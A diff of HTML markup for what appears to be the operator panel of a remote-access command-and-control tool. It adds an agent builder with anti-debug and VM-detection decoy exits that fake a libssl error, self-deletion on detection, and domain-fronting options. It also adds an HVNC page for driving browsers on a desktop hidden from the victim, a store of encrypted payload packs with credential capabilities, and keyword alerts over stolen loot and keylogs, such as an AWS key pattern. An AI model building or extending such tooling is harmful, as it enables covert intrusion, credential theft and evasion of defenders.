+                      <option value="quiet-exit">quiet-exit (silent exit 0)</option>
+                      <option value="self-remove">self-remove (delete own binary, exit 0)</option>
+                      <option value="ignore">ignore (keep running)</option>
+                    </select>
+                  </div>
+                  <div>
+                    <label class="form-label">Decoy message <span style="color:var(--text-muted);font-weight:400;">(blank = built-in fake libssl error)</span>
+                      <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Message printed to stderr when the decoy policy fires (CLI --decoy-message); wins over the config file and RCM_DECOY_MESSAGE."></i>
+                    </label>
+                    <input type="text" id="builder-decoy-message" placeholder="error while loading shared libraries: libssl.so.3" class="form-input form-mono" title="Decoy message baked into the agent (CLI --decoy-message).">
+                  </div>
+                  <label class="check-label" title="Delete the agent binary and exit when the anti-debug battery trips (CLI --self-delete-on-detection); the runtime env var RCM_SELF_DELETE_ON_DETECTION still overrides the baked value.">
+                    <input type="checkbox" id="builder-self-delete-on-detection">
+                    Self-delete on detection <span style="color:var(--text-muted);font-size:11px;">(--self-delete-on-detection)</span>
+                  </label>
+                </div>
+              </div>
+
               <!-- ── Advanced - collapsed by default ─────────────────── -->
               <div class="collapse-section">
                 <div class="collapse-header" onclick="window.BuilderManager.toggleSection('builder-advanced', this)">
                   <span>Advanced
-                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Infrequently needed switches: Authenticode signing (own .pfx or throwaway self-signed, with optional signature name/URL/CN and RFC 3161 timestamping), TLS SNI and ALPN overrides for domain fronting, hibernation mode (dweller agent that disconnects between task batches — not compatible with HTTP(S) transport), wake batch size, an automatic TCP pivot listener port, and the VM/hypervisor check (allow for cloud VPS targets)."></i>
+                    <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Infrequently needed switches: Authenticode signing (own .pfx or throwaway self-signed, with optional signature name/URL/CN and RFC 3161 timestamping), TLS SNI and ALPN overrides for domain fronting, hibernation mode (dweller agent that disconnects between task batches - not compatible with HTTP(S) transport), wake batch size, an automatic TCP pivot listener port, and the VM/hypervisor check (allow for cloud VPS targets)."></i>
                   </span>
                   <i class="fas fa-chevron-down collapse-chevron"></i>
                 </div>
@@ -1602,10 +1962,68 @@
                       </label>
                       <input type="number" id="builder-auto-pivot-port" min="1" max="65535" placeholder="1080" class="form-input" title="Port for the automatic TCP pivot listener on the agent.">
                     </div>
-                    <label class="check-label" style="align-self:end;" title="Skip the hypervisor/VM anti-analysis check. The agent normally decoy-exits when it detects a VM; enable for KVM/QEMU cloud VPS targets that would otherwise be refused.">
+                    <label class="check-label" style="align-self:end;" title="Skip the hypervisor/VM anti-analysis check. The agent normally decoy-exits when it detects a VM; enable for KVM/QEMU cloud VPS targets that would otherwise be refused. WITHOUT this, an agent launched on a VM prints a fake error (default: a fake libssl.so.1.1 loader error) and exits a few seconds after start - it looks like a crash and TLS never connects. Decoy trips are logged on the target in data/logs/agent-selfdefense.log.">
                       <input type="checkbox" id="builder-allow-vm">
                       Allow VMs <span style="color:var(--text-muted);font-size:11px;">(skip hypervisor check, for cloud VPS targets)</span>
                     </label>
+                    <div id="builder-allow-vm-hint" style="grid-column:1 / -1;color:var(--text-muted);font-size:11px;margin-top:-4px;">
+                      Targets on KVM/VMware/Hyper-V/cloud VPS: enable <b>Allow VMs</b> - otherwise the agent decoy-exits seconds after launch (looks like a crash; never connects). Trips leave a breadcrumb in <span class="form-mono">data/logs/agent-selfdefense.log</span> on the target.
+                    </div>
+                  </div>
+                  <div>
+                    <label class="form-label">Cross-target triple <span style="color:var(--text-muted);font-weight:400;">(blank = platform default)</span>
+                      <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Rust target triple replacing the platform-derived one (CLI --target), e.g. aarch64-unknown-linux-musl or armv7-unknown-linux-musleabihf for ARM/32-bit builds. Requires 'rustup target add <triple>' on the server. exe/service/stager formats only - the shellcode conversions are x64-Windows-specific."></i>
+                    </label>
+                    <input type="text" id="builder-target" placeholder="aarch64-unknown-linux-musl" class="form-input form-mono" list="builder-target-triples"
+                           title="Rust cross-target triple (CLI --target); blank = derive from the platform.">
+                    <datalist id="builder-target-triples">
+                      <option value="aarch64-unknown-linux-musl"></option>
+                      <option value="armv7-unknown-linux-musleabihf"></option>
+                      <option value="armv7-unknown-linux-gnueabihf"></option>
+                      <option value="i686-unknown-linux-musl"></option>
+                      <option value="i686-pc-windows-gnu"></option>
+                    </datalist>
+                  </div>
+                  <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:10px;">
+                    <div>
+                      <label class="form-label">Egress proxy URL <span style="color:var(--text-muted);font-weight:400;">(blank = direct/system)</span>
+                        <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;" title="Explicit egress proxy for the agent (CLI --proxy-url), e.g. http://proxy.corp.com:8080. Only the http/https transports honor it (HTTP CONNECT); raw TLS/TCP/named-pipe connect directly."></i>
+                      </label>
+                      <input type="text" id="builder-proxy-url" placeholder="http://proxy.corp.com:8080" class="form-input form-mono" title="Egress proxy URL for the agent (CLI --proxy-url); http/https transports only.">
+                    </div>
+                    <div>
+                      <label class="form-label">Proxy user</label>
+                      <input type="text" id="builder-proxy-user" class="form-input form-mono" title="Proxy username (CLI --proxy-user; requires a proxy URL).">
+                    </div>
+                    <div>
+                      <label class="form-label">Proxy password</label>
+                      <input type="password" id="builder-proxy-pass" class="form-input" title="Proxy password (CLI --proxy-pass; requires a proxy URL).">
+                    </div>
+                  </div>
+                  <label class="check-label" title="Permit building on a STABLE Rust toolchain (CLI --allow-stable-leak). Stable cannot strip panic file:line metadata, so the binary leaks source-tree paths - throwaway dev builds only.">
+                    <input type="checkbox" id="builder-allow-stable-leak">
+                    Allow stable toolchain <span style="color:var(--text-muted);font-size:11px;">(--allow-stable-leak; leaks build paths - dev only)</span>
+                  </label>
+                  <!-- Custom profile / fallback chain: inline JSON, Advanced mode only -->
+                  <div class="artifact-sub-collapse">
+                    <div class="collapse-header" style="border:1px solid var(--border);margin:0;" onclick="window.BuilderManager.toggleSection('builder-profile-json-body', this)">
+                      <span>Custom profile / fallback JSON <span style="color:var(--text-muted);font-weight:400;text-transform:none;letter-spacing:0;">(optional - profile JSON overrides the traffic profile)</span>
+                        <i class="fas fa-circle-question" onclick="event.stopPropagation()" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Inline malleable-profile and fallback-chain JSON, the same schemas the CLI's --profile-file / --fallback-file expect (see traffic_profiles/*.json and fallback_profiles/*.json). The server materializes them to per-job temp files. A broken document is rejected before the build starts."></i>
+                      </span>
+                      <i class="fas fa-chevron-down collapse-chevron"></i>
+                    </div>
+                    <div id="builder-profile-json-body" class="collapse-body hidden" style="padding:10px 2px 0;">
+                      <div style="display:flex;flex-direction:column;gap:10px;">
+                        <div>
+                          <label class="form-label">Malleable profile JSON <span style="color:var(--text-muted);font-weight:400;">(blank = use the dropdown profile)</span></label>
+                          <textarea id="builder-profile-json" rows="5" class="form-input form-mono" placeholder='{"http": {...}}' title="Inline malleable-profile JSON (CLI --profile-file schema); overrides the traffic profile when set."></textarea>
+                        </div>
+                        <div>
+                          <label class="form-label">Fallback chain JSON <span style="color:var(--text-muted);font-weight:400;">(blank = none)</span></label>
+                          <textarea id="builder-fallback-json" rows="5" class="form-input form-mono" placeholder='{"endpoints": [...]}' title="Inline fallback-chain JSON (CLI --fallback-file schema)."></textarea>
+                        </div>
+                      </div>
+                    </div>
                   </div>
                 </div>
               </div>
@@ -1680,7 +2098,7 @@
         <div class="card">
           <div class="card-header">
             <span class="card-title"><i class="fas fa-history"></i> Previous Builds
-              <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Every build job with its status, start/finish times and actions. Times show your browser's local timezone — click a time to flip it to UTC and back. Actions: download the artifact (green), copy the unauthenticated public link (cyan), or reopen the full log (gray)."></i>
+              <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Every build job with its status, start/finish times and actions. Times show your browser's local timezone - click a time to flip it to UTC and back. Actions: download the artifact (green), copy the unauthenticated public link (cyan), or reopen the full log (gray)."></i>
             </span>
           </div>
           <div class="table-scroll-wrapper">
@@ -1695,6 +2113,48 @@
               </thead>
               <tbody id="builder-jobs-tbody">
                 <tr class="empty-row"><td colspan="5">No builds yet</td></tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+
+      <!-- ── BUILDS (persistent registry) ───────────────────────────── -->
+      <div id="page-builds" class="hidden">
+        <div class="page-header">
+          <div>
+            <h1 class="page-title">Builds</h1>
+            <p class="page-subtitle">Persistent build registry - every recorded build with its download URL</p>
+          </div>
+          <div class="page-actions">
+            <button onclick="window.Builds.refresh()" class="btn btn-ghost btn-sm"
+                    title="Reload the build registry (GET /api/builds)">
+              <i class="fas fa-sync"></i><span class="hide-mobile">Refresh</span>
+            </button>
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="card-header">
+            <span class="card-title"><i class="fas fa-archive"></i> Recorded Builds
+              <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;font-size:10px;" title="Persisted server-side in data/builds/builds.jsonl (one JSON record per build, tombstoned on delete - survives server restarts, unlike the in-memory job list on the Builder page). Actions: copy the authenticated download URL, download the artifact (fetch+blob so X-API-KEY is sent), or tombstone the record."></i>
+            </span>
+          </div>
+          <div class="table-scroll-wrapper">
+            <table class="data-table">
+              <thead>
+                <tr>
+                  <th>Time</th>
+                  <th>Build ID</th>
+                  <th class="hide-mobile">Platform</th>
+                  <th class="hide-mobile">Profile</th>
+                  <th class="hide-mobile">Size</th>
+                  <th class="hide-mobile">SHA-256</th>
+                  <th>Actions</th>
+                </tr>
+              </thead>
+              <tbody id="builds-tbody">
+                <tr class="empty-row"><td colspan="7">No builds recorded yet</td></tr>
               </tbody>
             </table>
           </div>
@@ -1781,6 +2241,242 @@
               </thead>
               <tbody id="queue-tbody">
                 <tr class="empty-row"><td colspan="5">Select a session to view its queue</td></tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+
+      <div id="page-hvnc" class="hidden">
+        <div class="page-header">
+          <div>
+            <h1 class="page-title">HVNC</h1>
+            <p class="page-subtitle">Hidden virtual desktop: view and control an invisible desktop session</p>
+            <p class="page-subtitle" style="color:var(--accent);max-width:900px;">HVNC runs on a separate hidden desktop &mdash; it is NOT the desktop the user sees. Anything you open there is invisible to them. To view or control the user&#39;s live (visible) desktop, use Remote Access &gt; Screen.</p>
+          </div>
+          <div class="page-actions">
+            <span id="hvnc-status-pill" class="pill">idle</span>
+            <button onclick="window.HvncManager.refreshStatus()" class="btn btn-ghost btn-sm" title="Re-read the HVNC status from the agent (desktop name, frame count, errors). The status also refreshes automatically every few seconds.">
+              <i class="fas fa-sync"></i>
+            </button>
+          </div>
+        </div>
+
+        <div class="card" style="margin-bottom:16px;">
+          <div class="card-body" style="display:flex;gap:10px;align-items:flex-end;flex-wrap:wrap;">
+            <div style="min-width:220px;">
+              <label class="form-label">Session</label>
+              <select id="hvnc-session" class="form-select" title="Target agent session. The list refreshes automatically and prunes dead sessions."
+                      onchange="window.HvncManager.stopStream();window.HvncManager.refreshStatus()"></select>
+            </div>
+            <div>
+              <label class="form-label">FPS</label>
+              <input type="number" id="hvnc-fps" class="form-input" value="8" min="1" max="30" style="width:70px;" title="Frames per second streamed from the hidden desktop (1-30). Higher = smoother but more bandwidth.">
+            </div>
+            <div>
+              <label class="form-label">Quality</label>
+              <input type="number" id="hvnc-quality" class="form-input" value="60" min="10" max="95" style="width:70px;" title="JPEG quality (10-95). Higher = sharper image, larger frames.">
+            </div>
+            <div>
+              <label class="form-label">Desktop name (blank = random)</label>
+              <input type="text" id="hvnc-desktop-name" class="form-input form-mono" placeholder="auto" title="Windows desktop name to create. Leave blank for a random name. Only used when HVNC starts - changing it later requires Stop then Start.">
+            </div>
+            <button onclick="window.HvncManager.start()" class="btn btn-primary" title="Create (or attach to) the hidden desktop and start streaming it into the canvas below. Clicking Start again while running is safe - it re-attaches instead of restarting.">
+              <i class="fas fa-play"></i> Start
+            </button>
+            <button onclick="window.HvncManager.stop()" class="btn btn-ghost" title="Tear down the hidden desktop. Apps running on it are closed.">
+              <i class="fas fa-stop"></i> Stop
+            </button>
+          </div>
+          <div class="card-body" style="display:flex;gap:16px;flex-wrap:wrap;border-top:1px solid var(--border);">
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-seed-explorer" checked title="Start explorer.exe on the hidden desktop when HVNC starts (gives you a shell/taskbar to work with)."> explorer.exe
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-seed-chrome" checked title="Start Chrome on the hidden desktop (a browser window you can drive invisibly)."> chrome
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-seed-edge" title="Start Edge on the hidden desktop."> edge
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-seed-firefox" title="Start Firefox on the hidden desktop."> firefox
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-seed-brave" title="Start Brave on the hidden desktop."> brave
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-seed-opera" title="Start Opera on the hidden desktop."> opera
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-seed-vivaldi" title="Start Vivaldi on the hidden desktop."> vivaldi
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-opt-clipboard" checked title="Mirror the hidden desktop clipboard to the panel (and back) so you can paste between your machine and the hidden session."> clipboard sync
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-opt-autoshow" checked title="Periodically force-show helper windows on the hidden desktop (some apps hide their windows on non-visible desktops; this keeps them capturable)."> auto-show windows
+            </label>
+            <label class="form-label" style="display:flex;gap:6px;align-items:center;">
+              <input type="checkbox" id="hvnc-opt-hooks" title="Apply per-app profile hooks (stealth tweaks for specific browsers/apps) on the hidden desktop. Leave off unless you know you need it."> profile hooks
+            </label>
+          </div>
+        </div>
+
+        <div class="card" id="hvnc-view-card" style="margin-bottom:16px;">
+          <div class="card-body">
+            <div style="display:flex;gap:4px;flex-wrap:wrap;align-items:center;margin-bottom:8px;">
+              <span style="font-size:11px;color:#6e7681;margin-right:2px;">keys:</span><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Esc to the remote session" onclick="window.HvncManager.sendCombo([27])">Esc</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Tab to the remote session" onclick="window.HvncManager.sendCombo([9])">Tab</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Alt+Tab to the remote session" onclick="window.HvncManager.sendCombo([18,9])">Alt+Tab</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Alt+F4 to the remote session" onclick="window.HvncManager.sendCombo([18,115])">Alt+F4</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Ctrl+Esc to the remote session" onclick="window.HvncManager.sendCombo([17,27])">Ctrl+Esc</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Ctrl+Shift+Esc to the remote session" onclick="window.HvncManager.sendCombo([17,16,27])">Ctrl+Shift+Esc</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Win to the remote session" onclick="window.HvncManager.sendCombo([91])">Win</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Win+R to the remote session" onclick="window.HvncManager.sendCombo([91,82])">Win+R</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Win+E to the remote session" onclick="window.HvncManager.sendCombo([91,69])">Win+E</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send Win+D to the remote session" onclick="window.HvncManager.sendCombo([91,68])">Win+D</button><button class="btn btn-sm btn-ghost" style="padding:3px 8px;font-size:11px;" title="Send PrtSc to the remote session" onclick="window.HvncManager.sendCombo([44])">PrtSc</button>
+              <span style="flex:1;"></span>
+              <button class="btn btn-sm btn-ghost" title="Expand the viewer to fill the screen (scales the image; never changes the hidden desktop resolution)"
+                      onclick="window.HvncManager.toggleFullscreen()">
+                <i class="fas fa-expand"></i> Fullscreen
+              </button>
+            </div>
+            <canvas id="hvnc-canvas" tabindex="0" title="Live view of the hidden desktop. Click to focus, then type/click normally - input goes to the hidden desktop, never to the user&#39;s real session. Right-click = right mouse button."
+                    style="width:100%;background:#000;border:1px solid var(--border);outline:none;cursor:crosshair;"></canvas>
+            <div id="hvnc-status-line" class="form-mono" style="margin-top:8px;color:var(--text-dim);"></div>
+          </div>
+        </div>
+
+        <div class="card" style="margin-bottom:16px;">
+          <div class="card-body" style="display:flex;gap:10px;align-items:flex-end;flex-wrap:wrap;">
+            <div style="min-width:220px;">
+              <label class="form-label">View rect (x,y,w,h - blank = full desktop)</label>
+              <input type="text" id="hvnc-rect" class="form-input form-mono" placeholder="0,0,1280,800" title="Crop the capture area as x,y,width,height. Blank captures the full hidden desktop. Smaller rects = less bandwidth.">
+            </div>
+            <button onclick="window.HvncManager.applyRect()" class="btn btn-ghost" title="Apply the capture crop (x,y,width,height) live, without restarting HVNC. Blank the field first to return to full-desktop capture.">
+              <i class="fas fa-crop"></i> Apply rect
+            </button>
+          </div>
+        </div>
+
+        <div class="card" style="margin-bottom:16px;">
+          <div class="card-body">
+            <label class="form-label">Hidden-desktop clipboard</label>
+            <textarea id="hvnc-clip-text" class="form-input form-mono" rows="3"
+                      placeholder="Clipboard contents synced from the hidden desktop"></textarea>
+            <div style="margin-top:8px;display:flex;gap:8px;">
+              <button onclick="window.HvncManager.clipPush()" class="btn btn-primary btn-sm" title="Copy the text in the box above onto the hidden desktop clipboard.">
+                <i class="fas fa-upload"></i> Push to hidden desktop
+              </button>
+              <button onclick="window.HvncManager.clipPull()" class="btn btn-ghost btn-sm" title="Fetch the last clipboard content synced FROM the hidden desktop into the box above.">
+                <i class="fas fa-download"></i> Pull last synced
+              </button>
+            </div>
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="card-body">
+            <label class="form-label">Extra apps to seed (saved in this browser)</label>
+            <div id="hvnc-seed-list" style="margin-bottom:10px;"></div>
+            <div style="display:flex;gap:8px;align-items:flex-end;flex-wrap:wrap;">
+              <div style="min-width:140px;">
+                <label class="form-label">Name</label>
+                <input type="text" id="hvnc-seed-name" class="form-input" placeholder="notepad">
+              </div>
+              <div style="flex:1;min-width:240px;">
+                <label class="form-label">Exe path</label>
+                <input type="text" id="hvnc-seed-exe" class="form-input form-mono" placeholder="C:\Windows\System32\notepad.exe">
+              </div>
+              <div style="flex:1;min-width:180px;">
+                <label class="form-label">Args</label>
+                <input type="text" id="hvnc-seed-args" class="form-input form-mono" placeholder="(optional)">
+              </div>
+              <button onclick="window.HvncManager.addSeed()" class="btn btn-primary btn-sm">
+                <i class="fas fa-plus"></i> Add
+              </button>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- ── DEPOT - dependency pack store (GET/POST/DELETE /api/deps) ── -->
+      <div id="page-depot" class="hidden">
+        <div class="page-header">
+          <div>
+            <h1 class="page-title">Depot</h1>
+            <p class="page-subtitle">Encrypted dependency packs - what skeleton builds embed or fetch on demand</p>
+          </div>
+          <div class="page-actions">
+            <button onclick="window.DepotManager.refresh()" class="btn btn-ghost btn-sm"
+                    title="Reload the depot index (GET /api/deps)">
+              <i class="fas fa-sync"></i><span class="hide-mobile">Refresh</span>
+            </button>
+          </div>
+        </div>
+
+        <div class="card" style="margin-bottom:16px;">
+          <div class="card-body" id="depot-summary"
+               style="display:flex;gap:18px;flex-wrap:wrap;font-size:12px;color:var(--text-dim);">
+            <span>Loading depot index&hellip;</span>
+          </div>
+        </div>
+
+        <div class="card" style="margin-bottom:16px;">
+          <div class="card-body" style="display:flex;flex-direction:column;gap:10px;">
+            <span style="color:var(--accent);font-size:11px;letter-spacing:.06em;text-transform:uppercase;font-weight:600;">Upload a dep pack
+              <i class="fas fa-circle-question" style="color:var(--text-muted);cursor:help;font-size:10px;" title="POST /api/deps (multipart): the plaintext dep file plus manifest fields. The server encrypts, signs and indexes it. Requires an operator role with execute permission."></i>
+            </span>
+            <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(160px,1fr));gap:10px;">
+              <div>
+                <label class="form-label" for="depot-up-id">Dep ID</label>
+                <input type="text" id="depot-up-id" class="form-input form-mono" placeholder="keyring"
+                       title="Dep identifier, e.g. keyring (multipart field 'id').">
+              </div>
+              <div>
+                <label class="form-label" for="depot-up-version">Version</label>
+                <input type="text" id="depot-up-version" class="form-input form-mono" placeholder="1.0.0"
+                       title="Dep version, strict x.y.z (multipart field 'version').">
+              </div>
+              <div>
+                <label class="form-label" for="depot-up-kind">Kind</label>
+                <input type="text" id="depot-up-kind" class="form-input form-mono" placeholder="rhai"
+                       title="Payload kind the agent loader dispatches on, e.g. rhai (multipart field 'kind').">
+              </div>
+              <div>
+                <label class="form-label" for="depot-up-platforms">Platforms <span style="color:var(--text-muted);font-weight:400;">(csv)</span></label>
+                <input type="text" id="depot-up-platforms" class="form-input form-mono" placeholder="windows,linux"
+                       title="Comma-separated target platforms (multipart field 'platforms').">
+              </div>
+              <div>
+                <label class="form-label" for="depot-up-caps">Capabilities <span style="color:var(--text-muted);font-weight:400;">(csv, optional)</span></label>
+                <input type="text" id="depot-up-caps" class="form-input form-mono" placeholder="creds"
+                       title="Comma-separated capabilities this dep grants (multipart field 'capabilities').">
+              </div>
+              <div>
+                <label class="form-label" for="depot-up-file">Pack file</label>
+                <input type="file" id="depot-up-file" class="form-input"
+                       title="Plaintext dep payload (multipart field 'file'); the server encrypts it at rest.">
+              </div>
+            </div>
+            <div>
+              <button class="btn btn-primary btn-sm" onclick="window.DepotManager.upload()"
+                      title="Upload the pack to the depot (POST /api/deps)">
+                <i class="fas fa-upload"></i> Upload pack
+              </button>
+              <span id="depot-up-status" class="form-mono" style="margin-left:10px;font-size:11px;color:var(--text-dim);"></span>
+            </div>
+          </div>
+        </div>
+
+        <div class="card">
+          <div style="overflow-x:auto;">
+            <table class="data-table">
+              <thead>
+                <tr>
+                  <th>ID</th>
+                  <th>Version</th>
+                  <th>Kind</th>
+                  <th>Platforms</th>
+                  <th>Capabilities</th>
+                  <th style="text-align:right;">Size</th>
+                  <th>Added</th>
+                  <th style="text-align:right;">Actions</th>
+                </tr>
+              </thead>
+              <tbody id="depot-tbody">
+                <tr class="empty-row"><td colspan="8">Loading depot index&hellip;</td></tr>
               </tbody>
             </table>
           </div>
@@ -1877,6 +2573,143 @@
         </div>
       </div>
 
+      <!-- ── A8: ALERTS ──────────────────────────────────────────────── -->
+      <div id="page-alerts" class="hidden">
+        <div class="page-header">
+          <div>
+            <h1 class="page-title">Alerts</h1>
+            <p class="page-subtitle">Keyword rules matching task results, loot and keylog ingests</p>
+          </div>
+          <div class="page-actions" style="display:flex;align-items:center;gap:8px;">
+            <button onclick="window.AlertManager.markAllRead(this)" class="btn btn-ghost btn-sm"
+                    title="Mark every fired alert as read">
+              <i class="fas fa-check-double"></i><span class="hide-mobile ml-1">Mark all read</span>
+            </button>
+            <button onclick="window.AlertManager.showForm()" class="btn btn-primary btn-sm"
+                    title="Create a new alert rule">
+              <i class="fas fa-plus"></i><span class="hide-mobile ml-1">New rule</span>
+            </button>
+            <button onclick="window.AlertManager.init()" class="btn btn-ghost btn-sm" title="Refresh">
+              <i class="fas fa-sync"></i>
+            </button>
+          </div>
+        </div>
+
+        <!-- Rule form (create / edit) - hidden until New/Edit -->
+        <div id="alert-form-card" class="card" style="display:none;margin-bottom:12px;">
+          <div class="card-header">
+            <span class="card-title" id="alert-form-title">New alert rule</span>
+            <button onclick="window.AlertManager.cancelForm()" class="icon-btn" title="Close form"
+                    aria-label="Close rule form">
+              <i class="fas fa-times"></i>
+            </button>
+          </div>
+          <div class="card-body" style="display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:12px;">
+            <div class="form-group" style="margin-bottom:0;">
+              <label class="form-label" for="alert-form-name">Name</label>
+              <input type="text" id="alert-form-name" class="form-input" maxlength="100"
+                     title="Short operator-facing rule name"
+                     placeholder="aws-keys">
+            </div>
+            <div class="form-group" style="margin-bottom:0;">
+              <label class="form-label" for="alert-form-scope">Scope</label>
+              <select id="alert-form-scope" class="form-select"
+                      title="global: match every session - session: match one session id">
+                <option value="global">global</option>
+                <option value="session">session</option>
+              </select>
+            </div>
+            <div class="form-group" style="margin-bottom:0;">
+              <label class="form-label" for="alert-form-session">Session id</label>
+              <input type="number" id="alert-form-session" class="form-input" min="1"
+                     title="Required only when scope is 'session'"
+                     placeholder="(session scope only)">
+            </div>
+            <div class="form-group" style="margin-bottom:0;">
+              <label class="form-label" for="alert-form-source">Source</label>
+              <select id="alert-form-source" class="form-select"
+                      title="result: task output - loot: collected file paths - keylog: keystroke dumps">
+                <option value="result">task result</option>
+                <option value="loot">loot</option>
+                <option value="keylog">keylog</option>
+              </select>
+            </div>
+            <div class="form-group" style="margin-bottom:0;grid-column:1/-1;">
+              <label class="form-label" for="alert-form-pattern">Pattern</label>
+              <input type="text" id="alert-form-pattern" class="form-input form-mono"
+                     title="Substring match (case-insensitive) or a regex when the kind is regex"
+                     placeholder="AKIA[0-9A-Z]{16}">
+            </div>
+            <div class="form-group" style="margin-bottom:0;">
+              <label class="form-label" for="alert-form-regex">Match kind</label>
+              <select id="alert-form-regex" class="form-select"
+                      title="substring: plain text contains - regex: regular expression (case-insensitive)">
+                <option value="0">substring</option>
+                <option value="1">regex</option>
+              </select>
+            </div>
+            <div class="form-group" style="margin-bottom:0;">
+              <label class="form-label" for="alert-form-severity">Severity</label>
+              <select id="alert-form-severity" class="form-select" title="Alert severity shown in the feed and toasts">
+                <option value="info">info</option>
+                <option value="low">low</option>
+                <option value="medium" selected>medium</option>
+                <option value="high">high</option>
+                <option value="critical">critical</option>
+              </select>
+            </div>
+            <div class="form-group" style="margin-bottom:0;grid-column:1/-1;">
+              <label class="form-label" for="alert-form-webhook">Webhook URL (optional)</label>
+              <input type="url" id="alert-form-webhook" class="form-input form-mono"
+                     title="POST the alert as JSON to this URL with retry and backoff - leave empty for panel-only alerts"
+                     placeholder="https://hooks.example.com/...">
+            </div>
+            <label class="log-dropdown-item" style="cursor:pointer;"
+                   title="Disabled rules never fire but keep their fired history">
+              <input type="checkbox" id="alert-form-enabled" checked><span>Enabled</span>
+            </label>
+          </div>
+          <div style="padding:0 16px 14px;display:flex;justify-content:flex-end;gap:8px;">
+            <button onclick="window.AlertManager.cancelForm()" class="btn btn-ghost btn-sm">Cancel</button>
+            <button id="alert-form-save" onclick="window.AlertManager.saveRule()"
+                    class="btn btn-primary btn-sm" title="Save the rule">
+              <i class="fas fa-save"></i> Save rule
+            </button>
+          </div>
+        </div>
+
+        <!-- Rules table -->
+        <div class="card" style="margin-bottom:12px;">
+          <div class="card-header">
+            <span class="card-title"><i class="fas fa-list-check mr-2"></i>Rules</span>
+          </div>
+          <div style="overflow-x:auto;">
+            <table class="data-table">
+              <thead>
+                <tr>
+                  <th>Name</th><th>Scope</th><th>Source</th><th>Pattern</th>
+                  <th>Severity</th><th class="text-center" title="Webhook configured">Hook</th>
+                  <th class="text-right">Actions</th>
+                </tr>
+              </thead>
+              <tbody id="alert-rules-tbody">
+                <tr><td colspan="7" class="p-6 text-center text-gray-500 italic">Loading…</td></tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+
+        <!-- Fired events feed -->
+        <div class="card" style="max-height:calc(100dvh - 480px);min-height:200px;display:flex;flex-direction:column;">
+          <div class="card-header" style="flex-shrink:0;">
+            <span class="card-title"><i class="fas fa-bolt mr-2"></i>Fired alerts</span>
+          </div>
+          <div id="alert-events-body" style="flex:1;overflow-y:auto;">
+            <p class="text-gray-500 p-6 text-center italic">Loading…</p>
+          </div>
+        </div>
+      </div>
+
     </div><!-- /page-wrapper -->
   </main>
 
@@ -1925,6 +2758,12 @@
       <button class="more-item" data-page="network" onclick="window.Router.navigate('network',event);window.MobileMore.close()">
         <i class="fas fa-project-diagram"></i><span>Network</span>
       </button>
+      <button class="more-item" data-page="remote" onclick="window.Router.navigate('remote',event);window.MobileMore.close()">
+        <i class="fas fa-desktop"></i><span>Remote</span>
+      </button>
+      <button class="more-item" data-page="hvnc" onclick="window.Router.navigate('hvnc',event);window.MobileMore.close()">
+        <i class="fas fa-eye-slash"></i><span>HVNC</span>
+      </button>
       <button class="more-item" data-page="files" onclick="window.Router.navigate('files',event);window.MobileMore.close()">
         <i class="fas fa-folder-open"></i><span>Files</span>
       </button>
@@ -1948,6 +2787,13 @@
       </button>
       <button class="more-item" data-page="iocs" onclick="window.Router.navigate('iocs',event);window.MobileMore.close()">
         <i class="fas fa-bug"></i><span>Artifacts</span>
+      </button>
+      <!-- A8: keyword alerts -->
+      <button class="more-item" data-page="alerts" onclick="window.Router.navigate('alerts',event);window.MobileMore.close()">
+        <i class="fas fa-bell"></i><span>Alerts</span>
+      </button>
+      <button class="more-item" data-page="depot" onclick="window.Router.navigate('depot',event);window.MobileMore.close()">
+        <i class="fas fa-cubes"></i><span>Depot</span>
       </button>
       <button class="more-item" onclick="window.Theme.toggle();window.MobileMore.close()">
         <i class="fas fa-circle-half-stroke"></i><span>Theme</span>
@@ -1978,17 +2824,63 @@
